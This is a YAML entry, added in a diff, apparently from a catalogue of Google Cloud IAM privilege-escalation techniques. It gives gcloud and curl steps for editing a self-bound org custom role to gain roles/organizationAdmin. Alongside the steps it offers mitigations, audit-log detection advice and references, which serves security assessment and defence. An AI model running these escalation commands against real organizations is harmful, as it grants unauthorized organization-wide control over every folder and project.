@@ -1,0 +1,183 @@
+id: gcp-iam-004
+name: iam.roles.update (org-scoped)
+category: self-escalation
+services:
+  - iam
+permissions:
+  required:
+    - permission: iam.roles.update
+      resourceType: org
+      resourceConstraints: Granted on an ORGANIZATION custom role (`organizations/{org}/roles/{role_id}`) that the attacker's principal is also bound to, letting it edit the role it holds. This is one of two alternative scopes for this technique -- use this entry when the editable custom role is organization-scoped (adding `resourcemanager.organizations.setIamPolicy` then yields organization-wide administrator)
+  additional:
+    - permission: iam.roles.get
+      resourceConstraints: "Required only by `gcloud iam roles update --add-permissions`, which reads the role's current `includedPermissions` before writing the appended list; not needed via the raw `roles.patch` REST API, which replaces `includedPermissions` wholesale"
+    - permission: iam.roles.list
+      resourceConstraints: Helpful for enumerating organization custom roles to identify which bound role is editable
+    - permission: resourcemanager.organizations.get
+      resourceConstraints: Helpful for confirming the current organization context and the lack of direct admin roles
+    - permission: resourcemanager.organizations.getIamPolicy
+      resourceConstraints: "Required only by `gcloud organizations add-iam-policy-binding`, which reads the org IAM policy before writing it back; not needed via the raw `setIamPolicy` REST API"
+description: "A principal bound to a custom role that also grants `iam.roles.update` on that role can edit the role's `includedPermissions` to add any permission -- most critically `resourcemanager.organizations.setIamPolicy`. Because the principal is a member of the role, it instantly inherits the newly-added permission after IAM propagation. It then uses `resourcemanager.organizations.setIamPolicy` to self-bind `roles/organizationAdmin` on the organization, achieving organization-wide administrator access that cascades to every folder and project under the org. This is the organization-scoped variant of `gcp-iam-003`: the same self-referential mechanism, but starting from an org-level custom role and reaching a materially higher-impact outcome (org admin rather than project owner). The key vulnerability is identical: the principal holds the role and can update the role, turning a least-privilege custom role into an open-ended permission vending machine."
+prerequisites:
+  - An organization custom role must exist that includes `iam.roles.update` on itself, scoped at the organization (`organizations/{org}/roles/...`) level
+  - The attacker's principal must be a member of (bound to) that same custom role
+  - Reaching organization administrator requires the org custom role (once edited) to grant `resourcemanager.organizations.setIamPolicy`, and the principal must be able to self-bind an org-level admin role such as `roles/organizationAdmin`
+exploitationSteps:
+  gcloud:
+    - step: 1
+      command: |
+        gcloud iam roles list \
+          --organization=ORG_ID
+      description: Enumerate organization custom roles to identify a role the attacker is bound to and can update. This reconnaissance requires the additional `iam.roles.list` permission.
+    - step: 2
+      command: |
+        gcloud iam roles describe CUSTOM_ROLE_ID \
+          --organization=ORG_ID
+      description: "Describe the editable custom role to confirm it grants `iam.roles.update`. This requires the additional `iam.roles.get` permission, which `gcloud iam roles update --add-permissions` also calls internally in step 3."
+    - step: 3
+      command: |
+        gcloud iam roles update CUSTOM_ROLE_ID \
+          --organization=ORG_ID \
+          --add-permissions=resourcemanager.organizations.setIamPolicy
+      description: "Add `resourcemanager.organizations.setIamPolicy` to the custom role. Because the attacker is a member of this role, they instantly inherit the newly-added permission after IAM propagation (~15 seconds). `gcloud iam roles update --add-permissions` reads the role first (`iam.roles.get`), so it requires that additional permission."
+    - step: 4
+      command: |
+        gcloud organizations add-iam-policy-binding ORG_ID \
+          --member=serviceAccount:ATTACKER_SA@PROJECT_ID.iam.gserviceaccount.com \
+          --role=roles/organizationAdmin
+      description: "Self-bind `roles/organizationAdmin` on the organization using the newly-acquired `resourcemanager.organizations.setIamPolicy` permission. `gcloud organizations add-iam-policy-binding` reads the org IAM policy first (`resourcemanager.organizations.getIamPolicy`), so it requires that additional permission."
+    - step: 5
+      command: |
+        gcloud GCP_RESOURCE_COMMAND \
+          --project=PROJECT_ID
+      description: Run any Google Cloud command as the escalated principal, which now holds `roles/organizationAdmin` on the organization and inherits effective admin across every folder and project under it
+  curl:
+    - step: 1
+      command: |
+        curl -sS -X PATCH \
+          -H "Authorization: Bearer $TOKEN" \
+          -H "Content-Type: application/json" \
+          -d '{
+            "includedPermissions": [
+              "iam.roles.update",
+              "resourcemanager.organizations.setIamPolicy"
+            ]
+          }' \
+          "https://iam.googleapis.com/v1/organizations/ORG_ID/roles/CUSTOM_ROLE_ID?updateMask=includedPermissions"
+      description: "Add `resourcemanager.organizations.setIamPolicy` to the custom role by PATCHing its `includedPermissions` via the raw `roles.patch` API. Unlike `gcloud iam roles update --add-permissions`, this replaces the entire permission list without reading the role first, so `iam.roles.get` is not required. Include all existing permissions in the list to avoid removing them."
+    - step: 2
+      command: |
+        curl -sS -X POST \
+          -H "Authorization: Bearer $TOKEN" \
+          -H "Content-Type: application/json" \
+          -d '{
+            "policy": {
+              "bindings": [
+                EXISTING_BINDINGS,
+                {
+                  "role": "roles/organizationAdmin",
+                  "members": ["serviceAccount:ATTACKER_SA@PROJECT_ID.iam.gserviceaccount.com"]
+                }
+              ]
+            }
+          }' \
+          "https://cloudresourcemanager.googleapis.com/v1/organizations/ORG_ID:setIamPolicy"
+      description: "Self-bind `roles/organizationAdmin` on the organization using the raw `setIamPolicy` REST API. Unlike `gcloud organizations add-iam-policy-binding`, this does not require a prior `getIamPolicy` read -- but including existing bindings in the policy body is recommended to avoid removing them."
+    - step: 3
+      command: |
+        curl -H "Authorization: Bearer $TOKEN" \
+          "https://cloudresourcemanager.googleapis.com/v1/organizations/ORG_ID"
+      description: Verify `roles/organizationAdmin` access by querying the organization as the escalated principal
+recommendation: |
+  Granting `iam.roles.update` to a principal that is also a member of the updated role creates a self-referential escalation path -- the principal can add any permission to the role and instantly inherit it, making the custom role boundary meaningless. At the organization scope, this vulnerability is especially severe: escalating to `roles/organizationAdmin` gives the attacker administrative access to every folder and project under the organization.
+
+  - **Never bind a principal to a custom role it can also update** - Break the self-reference. If a principal must administer org-level roles, ensure it is not itself a member of the roles it can edit. Keep role-administration permissions in a separate, tightly-held identity.
+  - **Restrict `iam.roles.update` on organization custom roles to dedicated administrators** - Org-level role editing is a high-privilege, rare operation. Only break-glass or org-platform-team identities should hold it; never workload service accounts.
+  - **Use IAM Conditions to scope role-administration bindings** - Add time-bound conditions so standing, unconditional org-role-edit access is not granted.
+  - **Monitor for changes to organization custom role `includedPermissions`** - Especially additions of high-impact permissions such as `resourcemanager.organizations.setIamPolicy`, `iam.serviceAccounts.getAccessToken`, or `iam.serviceAccounts.setIamPolicy`.
+  - Monitor Cloud Audit Logs for `iam.googleapis.com/UpdateRole` events on org-scoped custom roles (`organizations/{org}/roles/...`) where the modification adds high-impact permissions and the caller is a member of the updated role.
+  - Monitor for `cloudresourcemanager.googleapis.com/SetIamPolicy` events at the organization scope that add `roles/organizationAdmin` bindings, especially when the member being added is the same identity making the call.
+  - Use Policy Analyzer / IAM Recommender to identify identities that hold effective `iam.roles.update` on an organization custom role they are also bound to.
+limitations: |
+  This path requires the specific combination of (1) the attacker being a member of an organization custom role and (2) that same custom role granting `iam.roles.update` on itself. If the custom role grants `iam.roles.update` on a different role that the attacker does not hold, editing it does not directly benefit the attacker.
+
+  `resourcemanager.organizations.setIamPolicy` is not a starting permission -- it is manufactured mid-attack by editing the custom role.
+
+  Reaching org-wide administrator additionally requires the ability to set the IAM policy on the organization resource itself. If the org has a Deny Policy that blocks `setIamPolicy` on the organization node for the attacker's principal, the final self-binding step fails even after the permission is manufactured.
+
+  The blast radius is higher than the project-scoped variant (`gcp-iam-003`): `roles/organizationAdmin` cascades to every folder and project under the org, making this a full organization compromise rather than a single project compromise.
+discoveryAttribution:
+  firstDocumented:
+    author: Spencer Gietzen
+    organization: Rhino Security Labs
+    date: 2020
+    link: https://rhinosecuritylabs.com/gcp/privilege-escalation-google-cloud-platform-part-1/
+references:
+- title: Privilege Escalation in Google Cloud Platform - Part 1 (IAM) - Rhino Security Labs
+  url: https://rhinosecuritylabs.com/gcp/privilege-escalation-google-cloud-platform-part-1/
+- title: RhinoSecurityLabs/GCP-IAM-Privilege-Escalation - iam.roles.update exploit script
+  url: https://github.com/RhinoSecurityLabs/GCP-IAM-Privilege-Escalation/blob/master/ExploitScripts/iam.roles.update.py
+- title: GCP - IAM Privesc - HackTricks Cloud
+  url: https://cloud.hacktricks.wiki/en/pentesting-cloud/gcp-security/gcp-privilege-escalation/gcp-iam-privesc.html
+- title: GCPwn UPDATE_CUSTOM_ROLE_ADD_PERMISSIONS OpenGraph edge - Scott Weston / NetSPI
+  url: https://github.com/NetSPI/gcpwn/blob/acabc59d87fdc5dca86d919aa72faf7a628e2e9a/gcpwn/mappings/og_defined_edges.json#L68-L87
+relatedPaths:
+  - gcp-iam-001
+  - gcp-iam-002
+  - gcp-iam-003
+attackVisualization:
+  nodes:
+    - id: start
+      label: Starting Service Account
+      type: principal
+      description: |
+        The attacker's starting service account. It holds no organization-level roles of its own (no `roles/organizationAdmin`, etc.), but it is bound to an organization custom role that grants `iam.roles.update` on that same role. This self-referential binding is the core vulnerability: the SA can edit the permissions of the role it holds, effectively granting itself arbitrary permissions.
+
+    - id: custom_role
+      label: Editable Org Custom Role
+      type: resource
+      description: |
+        An organization custom role (e.g., `organizations/{org_id}/roles/editable_org_role`) that the starting service account is bound to. The role initially grants only `iam.roles.update` (scoped to itself), but because the SA can edit its `includedPermissions`, the role becomes a permission vending machine. The attacker adds `resourcemanager.organizations.setIamPolicy` to the role, and the SA instantly inherits it after IAM propagation (~15 seconds).
+
+    - id: org_admin
+      label: Organization Administrator
+      type: outcome
+      description: |
+        The starting service account manufactured `resourcemanager.organizations.setIamPolicy` by editing its own organization custom role, then used it to self-bind `roles/organizationAdmin` on the organization -- full organization-wide administrator access that cascades to every folder and project under the org. This is a materially higher-impact outcome than the project-scoped variant (gcp-iam-003).
+
+  edges:
+    - from: start
+      to: custom_role
+      label: iam.roles.update
+      description: |
+        The starting service account calls `iam.roles.update` on the organization custom role it is bound to, adding `resourcemanager.organizations.setIamPolicy` to the role's `includedPermissions`. This is the key self-referential action: the SA edits the very role it holds.
+
+        Command:
+        ```bash
+        gcloud iam roles update CUSTOM_ROLE_ID \
+          --organization=ORG_ID \
+          --add-permissions=resourcemanager.organizations.setIamPolicy
+        ```
+
+        The `gcloud iam roles update --add-permissions` variant requires the additional `iam.roles.get` permission (it reads the role first). The raw `roles.patch` REST API replaces `includedPermissions` wholesale and does not require `iam.roles.get`.
+
+    - from: custom_role
+      to: start
+      label: Inherits new permissions
+      description: |
+        Because the starting service account is a member of the organization custom role, it instantly inherits the manufactured `resourcemanager.organizations.setIamPolicy` permission after IAM propagation (~15 seconds). No additional API call is needed; the permission is granted automatically through the existing role binding.
+
+    - from: start
+      to: org_admin
+      label: resourcemanager.organizations.setIamPolicy
+      description: |
+        The starting service account uses the newly-inherited `resourcemanager.organizations.setIamPolicy` permission to self-bind `roles/organizationAdmin` on the organization -- a single API call that adds the SA to the org IAM policy with the `roles/organizationAdmin` role.
+
+        Command:
+        ```bash
+        gcloud organizations add-iam-policy-binding ORG_ID \
+          --member=serviceAccount:ATTACKER_SA@PROJECT_ID.iam.gserviceaccount.com \
+          --role=roles/organizationAdmin
+        ```
+
+        After IAM propagation, the SA has full organization-wide administrator access, including inherited effective admin over every folder and project under the org.
